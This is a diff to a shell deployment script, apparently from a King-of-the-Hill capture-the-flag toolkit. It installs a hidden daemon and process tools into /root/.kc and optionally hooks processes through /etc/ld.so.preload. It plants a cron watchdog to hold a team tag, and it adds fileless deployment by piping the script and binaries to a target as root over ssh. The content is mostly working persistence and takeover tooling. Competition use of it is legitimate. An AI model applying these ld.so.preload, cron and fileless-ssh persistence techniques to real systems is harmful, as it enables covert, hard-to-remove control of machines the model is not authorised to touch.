@@ -4,6 +4,12 @@
 #   ./deploy.sh                    # tag "mohyla"
 #   ./deploy.sh -t mohyla --no-preload --interval 100 --ro
 #
+#   # ЗВІДКИ ЗАВГОДНО — без жодного файлу на цілі:
+#   ssh -T root@TARGET 'bash -s -- -t mohyla' < deploy.sh
+#
+# Скрипт не потребує сусідніх файлів: kingd/kingguard.so/kgremove/procscan
+# беруться з $KC, якщо вже там, або зі STDIN-архіву (--from-stdin).
+#
 # Copies into /root/.kc (0700), starts kingd, optionally loads kingguard via
 # /etc/ld.so.preload, and plants ONE cron entry as a watchdog. Idempotent:
 # safe to re-run after a stage reset.
@@ -12,6 +18,18 @@
 #   * no firewall rules, no service removal, no iptables/nftables;
 #   * no mass-kill loop against other teams;
 #   * no writes outside /root, /etc/ld.so.preload, /dev/shm, /var/spool/cron.
+usage() {
+  cat <<'USAGE'
+deploy.sh — встановити kit на ціль
+  bash deploy.sh                 тег mohyla, preload, демон, cron
+  bash deploy.sh -t TEAM         інший тег
+  bash deploy.sh --no-preload    без /etc/ld.so.preload
+  bash deploy.sh --interval 100  частота демона, мс
+  bash deploy.sh --ro            + bind-mount ro після запису
+  ssh -T root@TARGET 'bash -s -- -t mohyla' < deploy.sh
+USAGE
+}
+
 set -eu
 
 TEAM="mohyla"
@@ -20,7 +38,8 @@ INTERVAL=100
 RO=""
 KC=/root/.kc
 KING=/root/king.txt
-SRC=$(cd -- "$(dirname -- "$0")" && pwd)
+# $0 = "bash" коли скрипт прийшов по stdin — тоді сусідніх файлів немає
+case ${0##*/} in bash|sh|dash) SRC="" ;; *) SRC=$(cd -- "$(dirname -- "$0")" 2>/dev/null && pwd) ;; esac
 
 while [ $# -gt 0 ]; do
   case $1 in
@@ -29,7 +48,7 @@ while [ $# -gt 0 ]; do
     --interval) INTERVAL=$2; shift 2 ;;
     --ro) RO=--ro; shift ;;
     --src) SRC=$2; shift 2 ;;
-    -h|--help) sed -n '2,16p' "$0"; exit 0 ;;
+    -h|--help) usage; exit 0 ;;
     *) echo "deploy: unknown arg $1" >&2; exit 2 ;;
   esac
 done
@@ -40,9 +59,22 @@ done
 [ -n "$TEAM" ] || { echo "deploy: -t TEAM required" >&2; exit 2; }
 case $TEAM in *[!A-Za-z0-9._\ -]*) echo "deploy: tag has odd characters" >&2; exit 2 ;; esac
 
-for f in kingd kingguard.so kgremove procscan kothmon.sh kick.sh teamenv.sh; do
-  [ -e "$SRC/$f" ] || { echo "deploy: $SRC/$f missing (run build.sh first)" >&2; exit 1; }
+# Джерело бінарників: або локальний dist (SRC), або вже наявний $KC.
+# По stdin скрипт приносить лише себе — бінарники мають бути доставлені окремо
+# (або вже лежати в $KC після попереднього запуску).
+need_missing=""
+for f in kingd kingguard.so kgremove procscan; do
+  [ -n "$SRC" ] && [ -e "$SRC/$f" ] && continue
+  [ -e "$KC/$f" ] && continue
+  need_missing="$need_missing $f"
 done
+if [ -n "$need_missing" ]; then
+  echo "deploy: немає:$need_missing" >&2
+  echo "  По stdin скрипт приносить тільки себе. Достав бінарники одним із способів:" >&2
+  echo "    [KALI] tar -C ~/ctf/kothkit -czf - kingd kingguard.so kgremove procscan | ssh -T root@TARGET 'tar -C /root/.kc -xzf -'" >&2
+  echo "    [TARGET] ssh -T root@TARGET 'bash -s' < deploy.sh   (після цього кроку вище)" >&2
+  exit 1
+fi
 
 echo "[1/6] staging $KC"
 install -d -m 0700 "$KC"
@@ -50,7 +82,6 @@ install -m 0755 "$SRC/kingd"        "$KC/kingd"
 install -m 0755 "$SRC/kgremove"     "$KC/kgremove"
 install -m 0755 "$SRC/procscan"     "$KC/procscan"
 install -m 0755 "$SRC/kothmon.sh"   "$KC/kothmon.sh"
-install -m 0755 "$SRC/kick.sh"      "$KC/kick.sh"
 install -m 0755 "$SRC/teamenv.sh"   "$KC/teamenv.sh"
 install -m 0755 "$SRC/kingguard.so" "$KC/kingguard.so"
 printf '%s\n' "$TEAM" >"$KC/tag"
@@ -69,9 +100,7 @@ printf '%s\n' "$TEAM" >"$KING"
 # content. If the mode is already unreadable that is the organisers' state, not
 # ours to "fix".
 
-# kick.sh ніколи не тримає IP тіммейтів на цілі: файл friends читається з
-# нашої Kali і передається в пам'ять, або взагалі не використовується.
-# На цілі лишається тільки список PID, яких не чіпати (він нічого не видає).
+# protect: PID-и, які не чіпати (нічого не видає)
 : >"$KC/protect"
 chmod 0600 "$KC/protect"
 
